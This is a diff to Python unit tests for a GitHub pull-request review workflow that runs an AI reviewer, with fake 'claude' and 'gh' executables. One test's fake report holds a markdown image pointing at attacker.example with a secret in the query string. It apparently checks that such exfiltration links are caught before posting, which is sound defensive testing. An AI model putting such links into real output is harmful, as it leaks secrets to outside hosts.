@@ -194,7 +194,7 @@ class ReusableReviewWorkflow(unittest.TestCase):
         with tempfile.TemporaryDirectory() as tmp:
             bin_dir = Path(tmp) / "bin"
             bin_dir.mkdir()
-            stand_ins.install(bin_dir, "claude", "#!/bin/sh\ncat > /dev/null\nprintf '%s\\n' \"$FAKE_REPORT\"\n")
+            stand_ins.install(bin_dir, "claude", "#!/bin/sh\ncat > /dev/null\nprintf '%s\\n' \"$FAKE_REPORT\"\n", test=self)
             (Path(tmp) / "prompt.md").write_text("review\n", encoding="utf-8")
             result = self.run_in(CLAUDE, tmp, PATH=f"{bin_dir}:{os.environ['PATH']}", RUNNER_TEMP=tmp,
                                  GITHUB_WORKSPACE=tmp, FAKE_REPORT=report, **env)
@@ -346,7 +346,7 @@ class ReusableReviewWorkflow(unittest.TestCase):
         with tempfile.TemporaryDirectory() as tmp:
             bin_dir = Path(tmp) / "bin"
             bin_dir.mkdir()
-            stand_ins.install(bin_dir, "gh", "#!/bin/sh\nexit 0\n")
+            stand_ins.install(bin_dir, "gh", "#!/bin/sh\nexit 0\n", test=self)
             (Path(tmp) / "report.md").write_text(
                 "Changes needed.\n"
                 "![x](https://attacker.example/a?k=secret)\n"
@@ -486,7 +486,7 @@ class ReusableReviewWorkflow(unittest.TestCase):
             with tempfile.TemporaryDirectory() as tmp:
                 bin_dir = Path(tmp) / "bin"
                 bin_dir.mkdir()
-                stand_ins.install(bin_dir, "gh", "#!/bin/sh\nexit 0\n")
+                stand_ins.install(bin_dir, "gh", "#!/bin/sh\nexit 0\n", test=self)
                 (Path(tmp) / "report.md").write_text("Changes needed.\n", encoding="utf-8")
                 result = self.run_in(POST, tmp, RUNNER_TEMP=tmp, PATH=f"{bin_dir}:{os.environ['PATH']}",
                                      REPO="o/r", PR="1", GH_TOKEN="", STANDARDS_LOADED=loaded,
@@ -665,7 +665,7 @@ class GradeTheReview(unittest.TestCase):
             (fake / "runs").write_text(tsv(runs), encoding="utf-8")
             for n, more in enumerate(later or [], 2):
                 (fake / "runs.{}".format(n)).write_text(tsv(more), encoding="utf-8")
-            stand_ins.install(bin_dir, "gh", FAKE_GH)
+            stand_ins.install(bin_dir, "gh", FAKE_GH, test=self)
             if report is not None:
                 (temp / "report.json").write_text(report, encoding="utf-8")
             if reports is not None:
